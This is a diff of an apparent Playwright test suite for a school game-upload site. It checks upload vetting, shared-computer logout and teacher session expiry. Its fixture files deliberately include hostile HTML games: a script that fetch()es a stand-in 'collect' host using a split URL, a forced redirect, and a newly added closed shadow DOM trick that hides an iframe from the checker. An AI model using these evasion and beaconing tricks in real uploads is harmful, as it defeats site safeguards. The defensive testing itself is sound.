@@ -38,6 +38,7 @@ BAD = {
     'sneak': doc('偷連', "<script>setTimeout(function () { fetch('htt' + 'ps://sneak.arcade-' + 'test.invalid/collect?d=1').catch(function () {}); }, 300);</script>"),
     'nav': doc('跳走', "<p>準備跳走</p><script>setTimeout(function () { location.href = 'htt' + 'ps://nav.arcade-' + 'test.invalid/'; }, 400);</script>"),
     'guess': doc('猜數字', "<p id=\"r\"></p><script>var n; do { n = prompt('猜一個 1 到 100 的數字'); } while (n !== '42'); document.getElementById('r').textContent = '猜對了';</script>"),
+    'shadow': doc('藏起來', '<div><template data-x=">" shadow' + 'rootmode="closed"><iframe srcdoc="x"></iframe></template></div>'),
     'hello': doc('打招呼', "<p id=\"r\"></p><script>alert('歡迎來玩'); document.getElementById('r').textContent = 'A1';</script><img src=\"https://img.arcade-test.invalid/a.png\" alt=\"\">"),
 }
 # 探針：上架後在試玩頁裡回報它看到的環境
@@ -89,8 +90,28 @@ def fx(name):
     return os.path.join(FIX, name)
 
 
+# 老師頁「自動檢查的結果」視窗（列出會連到的外部網站等，要老師確認）：
+# 和瀏覽器內建的確認視窗一樣處理，把內容記進 asked，然後按確定
+VET_WATCH = '''
+(() => {
+  const hook = () => {
+    const dlg = document.getElementById('vetDlg');
+    if (!dlg) return;
+    new MutationObserver(() => {
+      if (!dlg.open) return;
+      window.__noteVet(document.getElementById('vetTitle').textContent + '\\n' + document.getElementById('vetBody').innerText);
+      document.getElementById('vetOk').click();
+    }).observe(dlg, { attributes: true, attributeFilter: ['open'] });
+  };
+  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', hook); else hook();
+})();
+'''
+
+
 def open_page(ctx, label, url):
     page = ctx.new_page()
+    page.expose_function('__noteVet', lambda text: asked.setdefault(label, []).append(text))
+    page.add_init_script(VET_WATCH)
     log = logs.setdefault(label, [])
     page.on('pageerror', lambda e: log.append('PAGEERROR ' + str(e)[:300]))
     page.on('console', lambda m: log.append('CONSOLE ' + m.text[:300])
@@ -287,6 +308,9 @@ with sync_playwright() as pw:
     a.set_input_files('#file', files=html_file('nav.html', BAD['nav']))
     wait_err(a, '換成別的網頁')
     check('自動檢查：一開啟就想跳去別的網頁，擋下', True)
+    a.set_input_files('#file', files=html_file('shadow.html', BAD['shadow']))
+    wait_err(a, '宣告式 shadow DOM')
+    check('自動檢查：把內嵌網頁藏在系統看不到的地方（宣告式 shadow DOM），擋下', True)
     a.fill('#title', '')
     a.click('#send')
     check('沒通過檢查的檔案不會留著：送出時仍然要求選檔案', '請選擇遊戲檔' in a.locator('#errs .err').all_inner_texts())
@@ -336,6 +360,9 @@ with sync_playwright() as pw:
     check('選本名時提醒會公開', shown(b, '#realNote') and not shown(b, '#nickField'))
     b.click('#send')
     wait_toast(b, '已送出')
+    me_b = json.loads(b.evaluate("localStorage.getItem('arcade:me')") or '{}')
+    check('這台電腦記得上次填的座號與姓名，並標明是誰的（不是同一個人就不會帶入）',
+          me_b.get('name') == '陳小華' and me_b.get('key', '').startswith('p_') and me_b.get('key', '').endswith('_2'), me_b)
     pb = open_page(cB, '學生B', BASE + '/play.html?sub=' + sub_a)
     pb.wait_for_function("document.getElementById('msg').textContent.includes('沒有權限')")
     check('學生看不到別人還沒上架的作品', pb.locator('iframe').count() == 0)
@@ -574,9 +601,22 @@ with sync_playwright() as pw:
         item(t, '#games', 'No. ' + gid).locator('button:text-is("刪除")').click()
         wait_toast(t, '已刪除 No. ' + gid)
 
+    # 連到很多外部網站的檔案：確認視窗要把每一個都列出來，不能只列前幾個
+    many_hosts = ['h%d.arcade-test.invalid' % i for i in range(1, 10)]
+    g_many = direct_add('many.html', doc('很多網站', ''.join('<img src="https://%s/a.png" alt="">' % h for h in many_hosts)
+                                         + '<script src="https://cdn.jsdelivr.net/npm/x@1/x.js"></script>'), '很多網站')
+    vet_many = [m for m in asked.get('老師', []) if '《很多網站》' in m]
+    check('老師放上會連外部網站的檔案：確認視窗把每一個網站都列出來，常見的程式庫來源另外列',
+          len(vet_many) == 1 and all(h in vet_many[0] for h in many_hosts) and '9 個外部網站' in vet_many[0]
+          and 'cdn.jsdelivr.net' in vet_many[0], vet_many)
+    remove_game(g_many)
+
     g_probe = direct_add('probe.html', PROBE, '探針')
     v.goto(BASE + '/play.html?id=' + g_probe)
     fr = game_frame(v)
+    check('試玩頁：作品上方一直有一行提醒（這是同學做的作品，不要輸入真實的帳號密碼）',
+          v.is_visible('#caution') and '不要在裡面輸入任何真實的帳號或密碼' in v.inner_text('#caution')
+          and v.evaluate("document.querySelector('#stage iframe') !== null"), v.inner_text('#caution'))
     fr.wait_for_function("document.getElementById('out').textContent.includes('\"done\":true')", timeout=15000)
     out = json.loads(fr.inner_text('#out'))
     print('   探針看到的：', json.dumps(out, ensure_ascii=False))
@@ -873,6 +913,17 @@ with sync_playwright() as pw:
     check('被重設的學生：用新代碼進來，之前交的作品還在，可以交更新版', b.inner_text('#who') == '資一乙　2 號'
           and b.locator('#mine .item').count() == 1 and '打磚塊' in b.inner_text('#mine')
           and b.locator('#mine button', has_text='交更新版').count() == 1, b.inner_text('#mine'))
+    check('代碼被老師重設之後：這台電腦記住的座號與姓名已經清掉', b.evaluate("localStorage.getItem('arcade:me')") is None)
+    # 放一筆「別人留下來的」記錄：表單不能把它帶出來
+    b.evaluate("localStorage.setItem('arcade:me', JSON.stringify({ key: 'p_other_9', seat: 9, name: '別的同學', nick: '路人', mode: 'nick' }))")
+    b.reload()
+    b.wait_for_selector('#app:not([hidden])')
+    check('記住的資料不是這個人的：表單不帶入', b.input_value('#name') == '' and b.input_value('#nick') == '', [b.input_value('#name'), b.input_value('#nick')])
+    # 換成這個人自己的記錄：會帶入
+    b.evaluate("k => localStorage.setItem('arcade:me', JSON.stringify({ key: k, seat: 2, name: '陳小華', nick: '', mode: 'real' }))", me_b['key'])
+    b.reload()
+    b.wait_for_selector('#app:not([hidden])')
+    check('記住的資料是這個人的：表單帶入', b.input_value('#name') == '陳小華', b.input_value('#name'))
     answers['老師'] = ['2']
     t.click(pB + ' button:text-is("增加人數")')
     wait_toast(t, '已增加 2 組代碼')
@@ -895,15 +946,34 @@ with sync_playwright() as pw:
     check('刪除學生交的那一筆：學生端清空，已上架的作品不受影響', shown(a, '#mineEmpty') and '超級點點樂' in cards(v), cards(v))
 
     # ═════════ 共用電腦：離開 ═════════
-    b.evaluate("localStorage.getItem('arcade:me')")
-    check('這台電腦記得上次填的座號與姓名', '陳小華' in (b.evaluate("localStorage.getItem('arcade:me')") or ''))
+    check('離開之前：這台電腦還記著座號與姓名', '陳小華' in (b.evaluate("localStorage.getItem('arcade:me')") or ''))
+    b.evaluate("window.__sameDocument = true")
     b.click('#leave')
-    b.wait_for_selector('#gate:not([hidden])')
+    b.wait_for_function("!window.__sameDocument && !document.getElementById('gate').hidden")
     check('按「離開」：回到輸入代碼的畫面，記住的姓名清掉，匿名身分也登出', not shown(b, '#app') and b.evaluate("localStorage.getItem('arcade:me')") is None
           and b.evaluate("firebase.auth().currentUser === null"))
+    check('按「離開」之後整頁重新載入：頁面裡找不到前一個人的姓名', '陳小華' not in b.evaluate("document.documentElement.innerHTML"))
     b.reload()
     b.wait_for_selector('#gate:not([hidden])')
     check('離開之後重新整理：仍然要輸入代碼，看不到前一個人的東西', not shown(b, '#app') and fs_list(b, 'submissions')['ok'] is False)
+
+    # ═════════ 老師：關掉的分頁又被打開 ═════════
+    def no_student_data(page):
+        # 登出之後，學生的姓名和代碼都不該還留在頁面裡（只是藏起來不算）
+        html = page.evaluate("document.documentElement.innerHTML")
+        return not any(x in html for x in ['陳小華', '林同學', code_a2])
+
+    t.reload()
+    t.wait_for_selector('#app:not([hidden])')
+    check('老師頁重新整理：不用重新登入', shown(t, '#app') and not no_student_data(t))
+    # 模擬「離開這一頁已經是兩分鐘前的事」：瀏覽器還原關掉的分頁時就是這樣
+    t.evaluate("window.addEventListener('pagehide', () => sessionStorage.setItem('arcade:left', String(Date.now() - 120000)))")
+    t.reload()
+    t.wait_for_function("document.getElementById('gateText').textContent.includes('重新開啟')", timeout=30000)
+    check('關掉的分頁隔一陣子又被打開：不沿用原本的登入，要重新登入', not shown(t, '#app') and t.is_visible('#login')
+          and fs_list(t, 'submissions')['ok'] is False and no_student_data(t))
+    google(t, 't1', 't1@mail.tncvs.tn.edu.tw')
+    t.wait_for_selector('#app:not([hidden])')
 
     # ═════════ 老師：閒置自動登出 ═════════
     t.clock.install()
@@ -913,13 +983,16 @@ with sync_playwright() as pw:
     t.clock.fast_forward(2 * 60 * 1000)
     t.wait_for_function("document.getElementById('gateText').textContent.includes('超過 30 分鐘沒有操作')", timeout=40000)
     check('閒置超過 30 分鐘：自動登出並說明，資料讀不到', not shown(t, '#app') and t.is_visible('#login') and fs_list(t, 'submissions')['ok'] is False)
+    check('閒置登出後整頁重新載入：頁面裡不留學生的姓名和代碼', no_student_data(t))
     google(t, 't1', 't1@mail.tncvs.tn.edu.tw')
     t.wait_for_selector('#app:not([hidden])')
 
+    t.evaluate("window.__sameDocument = true")
     t.click('#logout')
-    t.wait_for_function("document.getElementById('gateTitle').textContent === '老師登入'")
+    t.wait_for_function("!window.__sameDocument && document.getElementById('gateTitle').textContent === '老師登入' && !document.getElementById('gate').hidden")
     check('登出後回到登入畫面，資料讀不到', not shown(t, '#app') and fs_list(t, 'submissions')['ok'] is False
           and t.inner_text('#gateText') == '請用學校的 Google 帳號登入。')
+    check('登出後整頁重新載入，頁面裡不留學生資料；並提醒共用電腦要把 Google 帳號也登出', no_student_data(t) and shown(t, '#gateHint'))
 
     # 這些是瀏覽器擋下壞作品時留下的訊息，是預期中的：
     #   Unsafe attempt to initiate navigation／Content Security Policy／Refused to：擋下帶走頁面、擋下連線
